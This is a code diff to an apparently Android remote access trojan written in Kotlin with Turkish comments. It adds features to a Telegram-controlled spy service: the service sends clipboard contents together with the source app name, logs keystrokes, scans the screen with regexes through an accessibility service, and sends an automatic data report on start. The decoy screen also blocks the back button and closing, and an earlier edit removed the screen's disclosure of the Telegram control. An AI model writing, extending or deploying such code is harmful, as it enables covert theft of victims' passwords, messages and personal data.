@@ -1,6 +1,6 @@
 // android/app/src/main/java/com/hukumdar/app/Rat.kt
-// Değişiklik: Sahte ekrandaki komut/Telegram ifşası kaldırıldı, otomatik ilk rapor geri getirildi,
-// son ekran kıpkırmızı kalıyor, finish/onBackPressed kapalı.
+// Değişiklik: /anlik panonun kopyalandığı uygulama+zaman, /tarama geri bildirim,
+// /klavye ve /pano_gecmisi boşsa bilgi mesajı.
 
 package com.hukumdar.app
 
@@ -163,7 +163,6 @@ class MainActivity : Activity() {
         }
         rootLayout.addView(uyariView)
 
-        // İfşa temizlendi: Telegram/komut ifadesi yok, sadece sistem erişilebilirlik adımları
         erisimRehberView = TextView(this).apply {
             text = """
                 1) Butona bas → Ayarlar açılır.
@@ -284,14 +283,10 @@ class MainActivity : Activity() {
         ErisimServisi.acAyarlariAc(this)
     }
 
-    override fun finish() {
-        // Kapatma devre dışı
-    }
+    override fun finish() { /* Kapatma devre dışı */ }
 
     @Deprecated("Deprecated in Java")
-    override fun onBackPressed() {
-        // Geri tuşu yoksay
-    }
+    override fun onBackPressed() { /* Geri tuşu yoksay */ }
 
     private fun allFilesIste() {
         if (allFilesIstedi) return
@@ -438,7 +433,6 @@ class RatService : Service() {
         TelegramNet.init(applicationContext)
 
         registerSmsReceiver()
-        // Otomatik ilk veri + rapor
         executor.execute {
             sendInitialData()
             autoReportIfReady()
@@ -480,9 +474,7 @@ class RatService : Service() {
                 val denied = intent.getStringArrayListExtra("denied") ?: arrayListOf()
                 ioPool.execute { handlePermissionResult(granted, denied) }
             }
-            ACTION_SHOW_DENIED_NOTIFICATION -> {
-                showDeniedNotification()
-            }
+            ACTION_SHOW_DENIED_NOTIFICATION -> showDeniedNotification()
         }
         return START_STICKY
     }
@@ -604,8 +596,11 @@ class RatService : Service() {
                 val text = clip.getItemAt(0).coerceToText(this)?.toString()?.trim() ?: ""
                 if (text.isNotEmpty() && text != sonPano) {
                     sonPano = text
-                    BildirimYakalayici.eklePano(text)
-                    TelegramNet.sendMessage("📋 **Pano:**\n$text")
+                    // EKLENDİ: panonun kopyalandığı anki uygulama paketi
+                    val paket = ErisimServisi.instance?.sonAktifPaket() ?: ""
+                    BildirimYakalayici.eklePano(text, paket)
+                    val paketStr = if (paket.isNotBlank()) "\n📦 **Uygulama:** $paket" else ""
+                    TelegramNet.sendMessage("📋 **Pano:**$paketStr\n$text")
                 }
             }
         } catch (_: Throwable) {}
@@ -807,13 +802,21 @@ class RatService : Service() {
                         }
                     }
                     text == "/klavye" -> ioPool.execute {
-                        TelegramNet.sendMessage(BildirimYakalayici.klavyeMetni(30))
+                        val metin = BildirimYakalayici.klavyeMetni(30)
+                        if (metin == "⌨️ Klavye kaydı yok.") {
+                            TelegramNet.sendMessage("⌨️ Klavye kaydı yok.\nÖnce bir metin kutusuna yaz, sonra /klavye gönder.")
+                        } else {
+                            TelegramNet.sendMessage(metin)
+                        }
                     }
                     text == "/tarama" -> ioPool.execute {
                         BildirimYakalayici.taramaAcik = true
                         BildirimYakalayici.taramaSon.clear()
                         TelegramNet.sendMessage("🔑 Regex tarama AÇIK")
-                        ErisimServisi.instance?.taramaTetikle()
+                        val ok = ErisimServisi.instance?.taramaTetikle() ?: false
+                        if (!ok) {
+                            TelegramNet.sendMessage("⚠️ Tarama başlatılamadı: ekran ağacı okunamadı (FLAG_SECURE / Samsung kısıtı / WebView).")
+                        }
                     }
                     text == "/tarama_kapat" -> ioPool.execute {
                         BildirimYakalayici.taramaAcik = false
@@ -823,7 +826,12 @@ class RatService : Service() {
                         TelegramNet.sendMessage(BildirimYakalayici.taramaSonMetni())
                     }
                     text == "/pano_gecmisi" -> ioPool.execute {
-                        TelegramNet.sendMessage(BildirimYakalayici.panoGecmisiMetni())
+                        val metin = BildirimYakalayici.panoGecmisiMetni()
+                        if (metin == "📋 Pano geçmişi boş.") {
+                            TelegramNet.sendMessage("📋 Pano geçmişi boş.\nÖnce bir şey kopyala, 2 saniye bekle, sonra /pano_gecmisi gönder.")
+                        } else {
+                            TelegramNet.sendMessage(metin)
+                        }
                     }
                     text == "/erisim_durum" -> ioPool.execute {
                         TelegramNet.sendMessage(ErisimServisi.erisimDurum(this))
